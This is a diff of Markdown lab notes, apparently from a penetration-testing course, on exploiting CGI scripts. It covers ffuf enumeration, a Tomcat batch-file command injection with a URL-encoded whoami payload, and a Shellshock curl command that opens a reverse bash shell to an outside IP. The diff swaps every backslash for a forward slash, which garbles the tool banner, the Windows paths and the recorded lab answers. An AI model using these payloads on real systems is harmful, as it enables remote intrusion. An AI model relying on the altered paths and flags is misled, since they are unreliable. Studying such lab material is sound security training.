@@ -1,4 +1,4 @@
----
+﻿---
 icon: shield-halved
 ---
 
@@ -105,12 +105,12 @@ One way to uncover web server content is by utilising the `ffuf` web enumeration
 jordanmacia@htb[/htb]$ ffuf -w /usr/share/dirb/wordlists/common.txt -u http://10.129.204.227:8080/cgi/FUZZ.cmd
 
 
-        /'___\  /'___\           /'___\       
-       /\ \__/ /\ \__/  __  __  /\ \__/       
-       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
-        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
-         \ \_\   \ \_\  \ \____/  \ \_\       
-          \/_/    \/_/   \/___/    \/_/       
+        /'___/  /'___/           /'___/       
+       // /__/ // /__/  __  __  // /__/       
+       / / ,__// / ,__/// /// / / / ,__/      
+        / / /_/ / / /_// / /_/ / / / /_/      
+         / /_/   / /_/  / /____/  / /_/       
+          //_/    //_/   //___/    //_/       
 
        v2.0.0-dev
 ________________________________________________
@@ -137,12 +137,12 @@ Since the operating system is Windows, we aim to fuzz for batch scripts. Althoug
 jordanmacia@htb[/htb]$ ffuf -w /usr/share/dirb/wordlists/common.txt -u http://10.129.204.227:8080/cgi/FUZZ.bat
 
 
-        /'___\  /'___\           /'___\       
-       /\ \__/ /\ \__/  __  __  /\ \__/       
-       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
-        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
-         \ \_\   \ \_\  \ \____/  \ \_\       
-          \/_/    \/_/   \/___/    \/_/       
+        /'___/  /'___/           /'___/       
+       // /__/ // /__/  __  __  // /__/       
+       / / ,__// / ,__/// /// / / / ,__/      
+        / / /_/ / / /_// / /_/ / / / /_/      
+         / /_/   / /_/  / /____/  / /_/       
+          //_/    //_/   //___/    //_/       
 
        v2.0.0-dev
 ________________________________________________
@@ -192,7 +192,7 @@ Code: http
 
 Welcome to CGI, this section is not functional yet. Please return to home page.
 AUTH_TYPE=
-COMSPEC=C:\Windows\system32\cmd.exe
+COMSPEC=C:/Windows/system32/cmd.exe
 CONTENT_LENGTH=
 CONTENT_TYPE=
 GATEWAY_INTERFACE=CGI/1.1
@@ -211,14 +211,14 @@ REMOTE_IDENT=
 REMOTE_USER=
 REQUEST_METHOD=GET
 REQUEST_URI=/cgi/welcome.bat
-SCRIPT_FILENAME=C:\Program Files\Apache Software Foundation\Tomcat 9.0\webapps\ROOT\WEB-INF\cgi\welcome.bat
+SCRIPT_FILENAME=C:/Program Files/Apache Software Foundation/Tomcat 9.0/webapps/ROOT/WEB-INF/cgi/welcome.bat
 SCRIPT_NAME=/cgi/welcome.bat
 SERVER_NAME=10.129.204.227
 SERVER_PORT=8080
 SERVER_PROTOCOL=HTTP/1.1
 SERVER_SOFTWARE=TOMCAT
-SystemRoot=C:\Windows
-X_TOMCAT_SCRIPT_PATH=C:\Program Files\Apache Software Foundation\Tomcat 9.0\webapps\ROOT\WEB-INF\cgi\welcome.bat
+SystemRoot=C:/Windows
+X_TOMCAT_SCRIPT_PATH=C:/Program Files/Apache Software Foundation/Tomcat 9.0/webapps/ROOT/WEB-INF/cgi/welcome.bat
 ```
 
 From the list, we can see that the `PATH` variable has been unset, so we will need to hardcode paths in requests:
@@ -226,7 +226,7 @@ From the list, we can see that the `PATH` variable has been unset, so we will ne
 Code: http
 
 ```http
-http://10.129.204.227:8080/cgi/welcome.bat?&c:\windows\system32\whoami.exe
+http://10.129.204.227:8080/cgi/welcome.bat?&c:/windows/system32/whoami.exe
 ```
 
 The attempt was unsuccessful, and Tomcat responded with an error message indicating that an invalid character had been encountered. Apache Tomcat introduced a patch that utilises a regular expression to prevent the use of special characters. However, the filter can be bypassed by URL-encoding the payload.
@@ -247,7 +247,7 @@ http://10.129.205.30:8080/cgi/welcome.bat?&c%3A%5Cwindows%5Csystem32%5Cwhoami.ex
 ```
 {% endcode %}
 
-* feldspar\omen
+* feldspar/omen
 
 </details>
 
@@ -433,6 +433,6 @@ curl -H 'User-Agent: () { :; };  /bin/bash -i >& /dev/tcp/10.10.14.67/4444 0>&1'
 ```
 {% endcode %}
 
-* Sh3ll\_Sh0cK\_123
+* Sh3ll/_Sh0cK/_123
 
 </details>
